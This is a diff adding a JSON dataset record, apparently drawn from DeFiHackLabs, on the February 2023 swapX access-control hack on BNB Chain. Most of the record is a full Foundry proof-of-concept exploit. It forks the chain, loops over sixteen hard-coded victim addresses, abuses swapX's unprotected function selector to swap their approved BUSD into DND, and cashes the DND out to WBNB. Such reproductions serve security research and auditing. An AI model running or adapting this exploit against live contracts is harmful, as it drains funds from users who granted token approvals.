@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230227_swapx",
+  "slug": "swapx_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "- swapX",
+  "attack_date": "2023-02-27",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- swapX - Access Control - Lost: ~$1M - Lost: ~$1M",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1630111965942018049\n// https://twitter.com/peckshield/status/1630100506319413250\n// @TX\n// https://bscscan.com/tx/0x3ee23c1585474eaa4f976313cafbc09461abb781d263547c8397788c68a00160\n\ncontract ContractTest is Test {\n    address swapX = 0x6D8981847Eb3cc2234179d0F0e72F6b6b2421a01;\n    IERC20 DND = IERC20(0x34EA3F7162E6f6Ed16bD171267eC180fD5c848da);\n    IERC20 BUSD = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    Uni_Router_V2 Router = Uni_Router_V2(0x3a6d8cA21D1CF76F653A67577FA0D27453350dD8);\n    address[] victims = [\n        0x0b70e2Abe6F1A056E23658aED1FF9EF9901CB2A3,\n        0x210C9E1d9E0572da30B2b8b9ca57E5e380528534,\n        0x6906f738daFD4Bf14d6e3e979d4Aaf980FF5392D,\n        0x708a34D4C5a7D7fd39eE4DB0593be18df58fd227,\n        0x48ba64b8CBd8BBcE086E8e8ECc6f4De34AA35D08,\n        0xBF57dea8e19022562F002Da6b7bbe2A2DB85c2c0,\n        0x4148b0B927cC8246f65AF9B77dfA84b60565820c,\n        0x57070188BAA313c73fffDbA43c0ABE17fbFB41f9,\n        0x08943873222CE63eC48f8907757928dcb06af388,\n        0x047252B87FB7ecb7e29F8026dd117EB8B8E6cF0f,\n        0x8C51b7BB3f64845912616914455517DF294A0d0B,\n        0x91243b8242f13299C5af661ef5d19bfE0D3bf024,\n        0xfe23ea0CEC98D54A677F4aD3082D64f8A0207eB7,\n        0x54D7AFCaF140fA45Ff5387f0f2954bC913c0796F,\n        0x76bf18aFED5AcCFd59525D10ce15C4B8Cb64370d,\n        0xe5d985b7b934dc0e0E1043Fc11f50ba9E229465C\n    ];\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 26_023_088);\n        cheats.label(address(swapX), \"swapX\");\n        cheats.label(address(DND), \"DND\");\n        cheats.label(address(BUSD), \"BUSD\");\n        cheats.label(address(WBNB), \"WBNB\");\n        cheats.label(address(Router), \"Router\");\n    }\n\n    function testExploit() external {\n        deal(address(DND), address(this), 1_000_000 * 1e18);\n        for (uint256 i; i < victims.length; ++i) {\n            uint256 transferAmount = BUSD.balanceOf(victims[i]);\n            if (BUSD.allowance(victims[i], swapX) < transferAmount) {\n                transferAmount = BUSD.allowance(victims[i], swapX);\n                if (transferAmount == 0) continue;\n            }\n            address[] memory swapPath = new address[](3);\n            swapPath[0] = address(BUSD);\n            swapPath[1] = address(WBNB);\n            swapPath[2] = address(DND);\n            uint256 value = 0;\n            uint24[] memory array = new uint24[](16);\n            array[0] = 65_536;\n            array[11] = 257;\n            swapX.call(abi.encodeWithSelector(0x4f1f05bc, swapPath, transferAmount, value, array, victims[i]));\n        }\n\n        DNDToWBNB();\n\n        emit log_named_decimal_uint(\n            \"Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n    }\n\n    function DNDToWBNB() internal {\n        DND.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(DND);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokens(DND.balanceOf(address(this)), 0, path, address(this), block.timestamp);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-02/SwapX_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$1M"
+  }
+}
